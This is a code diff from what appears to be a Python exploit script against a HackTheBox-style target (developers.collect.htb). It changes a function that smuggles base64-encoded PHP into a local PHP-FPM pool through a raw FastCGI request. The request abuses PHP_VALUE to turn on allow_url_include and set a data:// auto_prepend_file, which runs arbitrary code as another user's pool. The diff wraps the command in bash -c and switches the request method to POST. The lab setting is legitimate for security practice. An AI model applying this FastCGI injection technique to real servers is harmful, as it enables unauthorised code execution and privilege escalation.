@@ -276,20 +276,23 @@ def ssh_args(key_path: str) -> list[str]:
 
 def run_victor_php(session_id: str, php_code: str) -> str:
     payload_b64 = base64.b64encode(php_code.encode()).decode()
-    remote_command = (
-        "PAYLOAD_B64=" + shlex.quote(payload_b64) + "; "
+    bash_script = (
+        "PAYLOAD_B64=" + shlex.quote(payload_b64) + "\n"
         + "PHP_VALUE=\"allow_url_include=1\"$'\\n'\"allow_url_fopen=1\"$'\\n'"
-        + "\"auto_prepend_file='data://text/plain\\;base64,$PAYLOAD_B64'\"; "
+        + "\"auto_prepend_file='data://text/plain\\;base64,$PAYLOAD_B64'\"\n"
         + "env -i PHP_VALUE=\"$PHP_VALUE\" "
         + "SCRIPT_FILENAME=/var/www/developers/public/index.php "
         + "SCRIPT_NAME=/var/www/developers/public/index.php "
         + "REQUEST_URI='/index.php?page=home' "
         + "QUERY_STRING='page=home' "
         + "HTTP_HOST=developers.collect.htb "
-        + "REQUEST_METHOD=GET "
+        + "REQUEST_METHOD=POST "
         + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000"
     )
+    remote_command = "bash -c " + shlex.quote(bash_script)
     output = run_www_command(session_id, remote_command)
+    if "TTP_FASTCGI_UID=" not in output and "TTP_NODE_STATUS=" not in output:
+        print("DEBUG FastCGI response tail:", output[-1800:], flush=True)
     check("Content-type:" in output or "Status:" in output,
           "www-data can submit a real FastCGI request to the victor pool")
     return output
